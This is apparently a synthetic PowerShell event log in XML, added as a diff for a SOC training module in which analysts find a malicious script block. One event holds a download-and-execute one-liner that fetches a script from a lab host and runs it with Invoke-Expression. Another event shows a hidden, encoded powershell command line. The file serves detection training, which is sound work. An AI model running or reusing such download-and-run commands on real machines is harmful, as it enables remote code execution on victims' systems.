@@ -1,0 +1,73 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!--
+  SYNTHETIC SAMPLE  -  SOC-200 Module 02  -  Microsoft-Windows-PowerShell/Operational
+  Shape matches `Get-WinEvent -LogName Microsoft-Windows-PowerShell/Operational | % { $_.ToXml() }`.
+  Host WS01. Scenario date 2026-12-15. Fake lab data only.
+
+  4104 = Script Block logging. The ScriptBlockText is the text the engine ACTUALLY ran,
+  i.e. the DECODED form of the -enc blob you saw on the command line in security.xml /
+  sysmon.xml. The malicious block [P2] corresponds to PID 6700 / the powershell ProcessGuid.
+-->
+<Events>
+
+  <!-- [P1] 09:30:02  4104  BENIGN  analyst's own test line (from content.md, proving logging works) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell" Guid="{a0c1853b-5c40-4b15-8766-3cf1c58f985a}"/>
+      <EventID>4104</EventID><Version>1</Version><Level>5</Level><Task>2</Task>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T09:30:02.551000000Z"/>
+      <EventRecordID>7731</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="MessageNumber">1</Data>
+      <Data Name="MessageTotal">1</Data>
+      <Data Name="ScriptBlockText">Write-Output "hello soc200"</Data>
+      <Data Name="ScriptBlockId">c0ffee11-2233-4455-6677-8899aabbccdd</Data>
+      <Data Name="Path"></Data>
+    </EventData>
+  </Event>
+
+  <!-- [P2] 10:03:42  4104  *** decoded downloader run by the hidden powershell (PID 6700) *** -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell" Guid="{a0c1853b-5c40-4b15-8766-3cf1c58f985a}"/>
+      <EventID>4104</EventID><Version>1</Version><Level>3</Level><Task>2</Task>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:42.498000000Z"/>
+      <EventRecordID>7902</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="MessageNumber">1</Data>
+      <Data Name="MessageTotal">1</Data>
+      <Data Name="ScriptBlockText">$w = New-Object System.Net.WebClient; $w.DownloadFile('http://updates.lab.local:8080/u.ps1', "$env:APPDATA\update.ps1"); IEX (Get-Content "$env:APPDATA\update.ps1" -Raw) # flag SOC200{sb_l0g_reveals_the_downloader}</Data>
+      <Data Name="ScriptBlockId">7a5b9d31-4e2c-4f8a-9b0d-1122aa33bb44</Data>
+      <Data Name="Path"></Data>
+    </EventData>
+  </Event>
+
+  <!-- [P3] 10:03:42  4103  module/pipeline execution detail for the same invocation (context) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell" Guid="{a0c1853b-5c40-4b15-8766-3cf1c58f985a}"/>
+      <EventID>4103</EventID><Version>1</Version><Level>4</Level><Task>106</Task>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:44.700000000Z"/>
+      <EventRecordID>7903</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="ContextInfo">        Severity = Informational
+        Host Application = powershell.exe -nop -w hidden -enc JAB3ACAAPQAgAE4AZQB3AC0ATwBiAGoA...
+        Engine Version = 5.1.19041.3996
+        User = CORP\jsmith
+        Connected User =
+        Runspace ID = 2f0a1b2c-3d4e-5f60-7182-93a4b5c6d7e8</Data>
+      <Data Name="Payload">CommandInvocation(Invoke-Expression): "Invoke-Expression"
+CommandInvocation(New-Object): "New-Object"</Data>
+    </EventData>
+  </Event>
+
+</Events>
